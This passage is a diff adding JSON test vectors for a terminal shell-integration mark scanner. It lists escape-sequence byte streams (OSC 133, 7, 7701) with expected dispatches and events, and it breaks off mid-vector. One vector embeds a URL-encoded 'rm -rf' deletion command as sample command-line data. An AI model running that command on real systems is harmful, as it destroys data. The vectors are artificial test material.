@@ -1,0 +1,4413 @@
+{
+ "about": [
+  "Shared vectors for the shell mark scanner. The Rust parser (crates/core/src/terminal/shell_marks.rs) and the",
+  "scanner of the mock UI must both produce exactly these results.",
+  "bytes: a session's output from its start. Each character is one byte (U+0000 to U+00FF).",
+  "keyed: whether the session was opened with `key`.",
+  "dispatch: every OSC 133, 7 and 7701 string in the bytes that ended properly, as number;payload and before any",
+  "verification. This is what a terminal hands to its handler for that number.",
+  "xterm: what xterm.js 6 hands to its handlers, where that is not the same list. It differs in two cases only.",
+  "Bytes that are not UTF-8: xterm.js drops them; the scanner keeps them as U+FFFD, or reads no string when they",
+  "are in the number. A number with nothing after it: xterm.js calls the handler with an empty payload.",
+  "events: what the output pump emits, each after exactly `at` bytes of the stream have gone out as data.",
+  "reads: where present, the lengths of the reads the stream arrives in. No result depends on where a read",
+  "ends, so every stream is also to be run whole and byte by byte; these are splits worth running as written."
+ ],
+ "key": "000102030405060708090a0b0c0d0e0f",
+ "vectors": [
+  {
+   "name": "bel",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "st",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001b\\",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "st_8bit_utf8",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u00c2\u009c",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "bare_esc_then_csi",
+   "note": "A bare ESC ends the string and starts the next sequence; the mark comes after the ESC.",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001b[31mX",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "bare_esc_then_osc",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001b]133;B\u0007",
+   "dispatch": [
+    "133;A",
+    "133;B"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 15,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "can_aborts",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u0018\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "sub_aborts",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001a\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "lf_inside",
+   "note": "C0 controls inside a string are dropped; what is left is not a number.",
+   "keyed": false,
+   "bytes": "\u001b]133;D;0\nrest\u0007",
+   "dispatch": [
+    "133;D;0rest"
+   ],
+   "events": [
+    {
+     "at": 15,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "cr_inside",
+   "keyed": false,
+   "bytes": "\u001b]133;D;0\rrest\u0007",
+   "dispatch": [
+    "133;D;0rest"
+   ],
+   "events": [
+    {
+     "at": 15,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "nul_inside",
+   "keyed": false,
+   "bytes": "\u001b]133;D;0\u0000\u0007",
+   "dispatch": [
+    "133;D;0"
+   ],
+   "events": [
+    {
+     "at": 11,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "tab_inside",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\tb\u0007",
+   "dispatch": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "ab",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "us_inside",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u001fb\u0007",
+   "dispatch": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "ab",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "fs_inside",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u001cb\u0007",
+   "dispatch": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "ab",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "del_inside",
+   "note": "DEL is part of the string.",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u007fb\u0007",
+   "dispatch": [
+    "133;G;a\u007fb"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "a\u007fb",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "utf8_body",
+   "keyed": false,
+   "bytes": "\u001b]7;file://h/\u00c3\u00a9\u00e6\u0097\u00a5\u00e6\u009c\u00ac\u0007",
+   "dispatch": [
+    "7;file://h/\u00e9\u65e5\u672c"
+   ],
+   "events": [
+    {
+     "at": 22,
+     "event": {
+      "kind": "cwd",
+      "host": "h",
+      "path": "/\u00e9\u65e5\u672c",
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "c1_nel_utf8_inside",
+   "note": "A C1 control written as UTF-8, other than ST and OSC, aborts the string.",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u00c2\u0085b\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "c1_osc_introducer_utf8",
+   "keyed": false,
+   "bytes": "\u00c2\u009d133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "raw_9c_byte",
+   "note": "A lone 0x9C is not a control. It is not UTF-8 either: the scanner keeps it as U+FFFD, so the letter is no longer a single A; xterm.js drops the byte.",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u009c\u0007",
+   "dispatch": [
+    "133;A\ufffd"
+   ],
+   "xterm": [
+    "133;A"
+   ],
+   "events": []
+  },
+  {
+   "name": "raw_9d_byte",
+   "keyed": false,
+   "bytes": "\u009d133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "raw_9c_mid",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u009cb\u0007",
+   "dispatch": [
+    "133;G;a\ufffdb"
+   ],
+   "xterm": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "a\ufffdb",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "raw_85_mid",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u0085b\u0007",
+   "dispatch": [
+    "133;G;a\ufffdb"
+   ],
+   "xterm": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "a\ufffdb",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "latin1_e9_mid",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u00e9b\u0007",
+   "dispatch": [
+    "133;G;a\ufffdb"
+   ],
+   "xterm": [
+    "133;G;ab"
+   ],
+   "events": [
+    {
+     "at": 12,
+     "event": {
+      "kind": "branch",
+      "name": "a\ufffdb",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "c1_st_then_text",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u00c2\u009cb\u0007",
+   "dispatch": [
+    "133;G;a"
+   ],
+   "events": [
+    {
+     "at": 11,
+     "event": {
+      "kind": "branch",
+      "name": "a",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "c1_osc_restart_inside",
+   "note": "The 8-bit introducer inside a string abandons it and starts a new one.",
+   "keyed": false,
+   "bytes": "\u001b]133;G;a\u00c2\u009d133;B\u0007",
+   "dispatch": [
+    "133;B"
+   ],
+   "events": [
+    {
+     "at": 17,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "split_esc_backslash",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001b\\\u001b]133;B\u001b\\",
+   "dispatch": [
+    "133;A",
+    "133;B"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 18,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "long_body_300",
+   "note": "No key: the command text is not read.",
+   "keyed": false,
+   "bytes": "\u001b]133;C;cmdline_url=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\u0007",
+   "dispatch": [
+    "133;C;cmdline_url=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+   ],
+   "events": [
+    {
+     "at": 321,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "long_body_300_keyed",
+   "keyed": true,
+   "bytes": "\u001b]133;C;cmdline_url=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;C;cmdline_url=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 356,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": {
+       "text": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+       "truncated": false,
+       "partial": false,
+       "late": false
+      },
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "title_then_mark",
+   "keyed": false,
+   "bytes": "\u001b]0;my title\u0007\u001b]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 21,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "unterminated_then_mark",
+   "keyed": false,
+   "bytes": "\u001b]133;D;0\u001b]133;A\u0007",
+   "dispatch": [
+    "133;D;0",
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 10,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 17,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "line_report_without_key",
+   "note": "Line reports count only with the session key.",
+   "keyed": false,
+   "bytes": "\u001b]7701;3;abc;;\u0007",
+   "dispatch": [
+    "7701;3;abc;;"
+   ],
+   "events": []
+  },
+  {
+   "name": "esc_esc",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u001b\u001b\\",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "tmux_envelope_nobody_unwrapped",
+   "keyed": false,
+   "bytes": "\u001bPtmux;\u001b\u001b]133;A\u0007\u001b\\",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 16,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_leading_zero",
+   "keyed": false,
+   "bytes": "\u001b]0133;A;v=2;sh=zsh\u0007",
+   "dispatch": [
+    "133;A;v=2;sh=zsh"
+   ],
+   "events": [
+    {
+     "at": 20,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_leading_zeros",
+   "keyed": false,
+   "bytes": "\u001b]0000133;D;0\u0007",
+   "dispatch": [
+    "133;D;0"
+   ],
+   "events": [
+    {
+     "at": 14,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_leading_zero_line_report",
+   "keyed": false,
+   "bytes": "\u001b]07701;I;v=1;s=zsh;o=1;kc=1\u0007",
+   "dispatch": [
+    "7701;I;v=1;s=zsh;o=1;kc=1"
+   ],
+   "events": []
+  },
+  {
+   "name": "number_leading_zero_line_report_keyed",
+   "keyed": true,
+   "bytes": "\u001b]07701;I;v=1;s=zsh;o=1;kc=1;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "7701;I;v=1;s=zsh;o=1;kc=1;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 64,
+     "event": {
+      "kind": "lineReport",
+      "body": "I;v=1;s=zsh;o=1;kc=1"
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_leading_zero_cwd",
+   "keyed": false,
+   "bytes": "\u001b]07;file://h/tmp\u0007",
+   "dispatch": [
+    "7;file://h/tmp"
+   ],
+   "events": [
+    {
+     "at": 18,
+     "event": {
+      "kind": "cwd",
+      "host": "h",
+      "path": "/tmp",
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_300_leading_zeros",
+   "note": "xterm.js adds the digits up, however many there are.",
+   "keyed": false,
+   "bytes": "\u001b]000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 308,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_zero_is_a_title",
+   "keyed": false,
+   "bytes": "\u001b]0;133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "number_longer",
+   "keyed": false,
+   "bytes": "\u001b]1330;A\u0007\u001b]1337;A\u0007\u001b]13;A\u0007\u001b]77010;x\u0007\u001b]70;file://h/p\u0007\u001b]77;file://h/p\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "number_not_digits",
+   "keyed": false,
+   "bytes": "\u001b]133a;A\u0007\u001b] 133;A\u0007\u001b]133 ;A\u0007\u001b]+133;A\u0007\u001b];133;A\u0007\u001b]x\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "number_split_by_c0",
+   "keyed": false,
+   "bytes": "\u001b]1\n33;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_alone",
+   "note": "A number with nothing after it is no string of ours. xterm.js calls the handler with an empty payload.",
+   "keyed": false,
+   "bytes": "\u001b]133\u0007\u001b]7701\u0007\u001b]7\u0007\u001b]133\u00c2\u009c",
+   "dispatch": [],
+   "xterm": [
+    "133;",
+    "7701;",
+    "7;",
+    "133;"
+   ],
+   "events": []
+  },
+  {
+   "name": "number_then_bytes_that_are_not_ascii",
+   "note": "The number must be digits and nothing else. xterm.js drops bytes that are not UTF-8 first.",
+   "keyed": false,
+   "bytes": "\u001b]133\u00c2;A\u0007\u001b]133\u00ff;A\u0007\u001b]133\u00c3\u00a9;A\u0007",
+   "dispatch": [],
+   "xterm": [
+    "133;A",
+    "133;A"
+   ],
+   "events": []
+  },
+  {
+   "name": "payload_empty",
+   "keyed": false,
+   "bytes": "\u001b]133;\u0007\u001b]7701;\u0007\u001b]7;\u0007",
+   "dispatch": [
+    "133;",
+    "7701;",
+    "7;"
+   ],
+   "events": []
+  },
+  {
+   "name": "esc_cr_bracket",
+   "note": "A terminal executes a C0 control after ESC and stays in the escape sequence.",
+   "keyed": false,
+   "bytes": "\u001b\r]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "esc_nul_bracket",
+   "keyed": false,
+   "bytes": "\u001b\u0000]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "esc_del_bracket",
+   "keyed": false,
+   "bytes": "\u001b\u007f]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "esc_esc_bracket",
+   "keyed": false,
+   "bytes": "\u001b\u001b]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "esc_can_bracket",
+   "keyed": false,
+   "bytes": "\u001b\u0018]133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "esc_sub_bracket",
+   "keyed": false,
+   "bytes": "\u001b\u001a]133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "esc_space_bracket",
+   "keyed": false,
+   "bytes": "\u001b ]133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "csi_bracket",
+   "keyed": false,
+   "bytes": "\u001b[]133;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "dcs_then_osc",
+   "keyed": false,
+   "bytes": "\u001bPq\u001b]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 11,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "esc_then_8bit_introducer",
+   "keyed": false,
+   "bytes": "\u001b\u00c2\u009d133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "c2_c2_9d",
+   "keyed": false,
+   "bytes": "\u00c2\u00c2\u009d133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 9,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "utf8_text_around_marks",
+   "note": "0x9D and 0xC2 inside ordinary UTF-8 text start nothing.",
+   "keyed": false,
+   "bytes": "caf\u00c3\u00a9 \u00c2\u00a9\u00e2\u009d\u009d\u001b]133;A\u0007\u00e2\u009d\u009d",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 19,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "exit_codes",
+   "keyed": false,
+   "bytes": "\u001b]133;D\u0007\u001b]133;D;\u0007\u001b]133;D;0\u0007\u001b]133;D;130\u0007\u001b]133;D;-1\u0007\u001b]133;D;+7\u0007\u001b]133;D; 7 \u0007\u001b]133;D;99999999999\u0007\u001b]133;D;2147483647\u0007\u001b]133;D;2147483648\u0007\u001b]133;D;-2147483648\u0007\u001b]133;D;1;err=x\u0007\u001b]133;D;0x10\u0007\u001b]133;D;--1\u0007\u001b]133;D;1.5\u0007",
+   "dispatch": [
+    "133;D",
+    "133;D;",
+    "133;D;0",
+    "133;D;130",
+    "133;D;-1",
+    "133;D;+7",
+    "133;D; 7 ",
+    "133;D;99999999999",
+    "133;D;2147483647",
+    "133;D;2147483648",
+    "133;D;-2147483648",
+    "133;D;1;err=x",
+    "133;D;0x10",
+    "133;D;--1",
+    "133;D;1.5"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 17,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 27,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 39,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 130,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 50,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": -1,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 61,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 7,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 73,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 7,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 93,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 112,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 2147483647,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 131,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 151,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": -2147483648,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 167,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 1,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 180,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 192,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 204,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "letters",
+   "note": "One letter, exactly: A, B, C, D or G.",
+   "keyed": false,
+   "bytes": "\u001b]133;A\u0007\u001b]133;B\u0007\u001b]133;C\u0007\u001b]133;D\u0007\u001b]133;G;main\u0007\u001b]133;a\u0007\u001b]133;b\u0007\u001b]133;AB\u0007\u001b]133; A\u0007\u001b]133;A \u0007\u001b]133;P;k=r\u0007\u001b]133;E\u0007\u001b]133;L\u0007\u001b]133;A;\u0007\u001b]133;B;x=1\u0007",
+   "dispatch": [
+    "133;A",
+    "133;B",
+    "133;C",
+    "133;D",
+    "133;G;main",
+    "133;a",
+    "133;b",
+    "133;AB",
+    "133; A",
+    "133;A ",
+    "133;P;k=r",
+    "133;E",
+    "133;L",
+    "133;A;",
+    "133;B;x=1"
+   ],
+   "events": [
+    {
+     "at": 8,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 16,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 24,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 32,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 45,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": false
+     }
+    },
+    {
+     "at": 125,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 137,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "kitty_continuation_prompt",
+   "note": "k=s marks a continuation prompt in kitty's protocol: not a prompt start.",
+   "keyed": false,
+   "bytes": "\u001b]133;A;k=s\u0007\u001b]133;A;click_events=1\u0007\u001b]133;A;v=2;k=s\u0007",
+   "dispatch": [
+    "133;A;k=s",
+    "133;A;click_events=1",
+    "133;A;v=2;k=s"
+   ],
+   "events": [
+    {
+     "at": 35,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "legacy_ignores_parameters",
+   "keyed": false,
+   "bytes": "\u001b]133;A;v=2;sh=zsh;bp=1\u0007\u001b]133;C;cmdline_url=rm%20-rf%20x;t=1\u0007",
+   "dispatch": [
+    "133;A;v=2;sh=zsh;bp=1",
+    "133;C;cmdline_url=rm%20-rf%20x;t=1"
+   ],
+   "events": [
+    {
